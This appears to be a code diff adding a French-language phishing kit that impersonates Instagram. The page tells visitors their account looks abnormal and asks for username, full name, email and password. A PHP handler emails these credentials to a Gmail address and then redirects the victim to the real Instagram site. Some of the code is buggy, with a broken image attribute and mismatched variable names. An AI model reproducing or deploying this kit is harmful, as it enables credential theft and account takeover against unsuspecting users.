@@ -1,0 +1,121 @@
+
+
+<!DOCTYPE html>
+<html lang="fr">
+ <link rel="stylesheet" href="style.css">   
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion - Instagram</title>
+    <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+
+
+    <div class="container">
+    <img src="https://i.postimg.cc/Sx6KyZkQ/1000002086.png alt="Instagram" style="max-height: 80px;">
+        <h4>Vérification de votre compte</h4>
+        <p>Votre compte semble anormal,
+        veuillez entrer vos informations pour que nous puissions mettre en place des restriction de sécurité. </p>
+<form method="POST" action="process_login.php">
+
+    <input type="text" name="username" placeholder="Nom d'utilisateur" required>
+
+    <input type="text" name="full_name" placeholder="Nom Complet" required>
+
+    <input type="text" name="email" placeholder="Email" required>
+
+    <input type="password" name="password" placeholder="Mot de passe" required>
+
+    <button type="submit">Se connecter</button>
+
+</form>
+    </div>
+    <script src="script.js"></script>
+</body>
+</html>
+
+
+<?php
+// process_login.php
+
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+        $username = $_POST['username'];
+    $full_name = $_POST['full_name'];
+    $email_or_number = $_POST['email'];
+    $password = $_POST['password'];
+    
+    
+    mail("instagramfounder22@gmail.com", " login", "Email: $email | Password: $password  | user_name: $user_name  | full_name: $full_name");
+    
+
+    // Ici, vous pouvez ajouter la logique pour vérifier les informations d'identification
+
+    // Redirection vers Instagram après la soumission
+    header("Location: https://www.instagram.com");
+    exit();
+}
+?>
+
+
+
+<style>
+
+body {
+    font-family: Arial, sans-serif;
+    background-color: #f0f0f0;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    margin: 0;
+}
+
+.container {
+    background-color: white;
+    padding: 20px;
+    border-radius: 5px;
+    box-shadow: 0 0 10px rgba(0, 0, 0, 0.1);
+}
+
+h1 {
+    text-align: center;
+}
+
+input {
+    width: 100%;
+    padding: 10px;
+    margin: 10px 0;
+    border: 1px solid #ccc;
+    border-radius: 5px;
+}
+
+button {
+    width: 100%;
+    padding: 10px;
+    background-color: #3897f0;
+    color: white;
+    border: none;
+    border-radius: 5px;
+    cursor: pointer;
+}
+
+button:hover {
+    background-color: #2a7dc1;
+}
+
+img{
+  position:relative_
+  right: 90px;
+}
+
+</style>
+
+<script>
+
+document.getElementById('loginForm').addEventListener('submit', function() {
+    alert("Assurez-vous que vos informations sont correctes avant de vous connecter !");
+});
+
+</script>
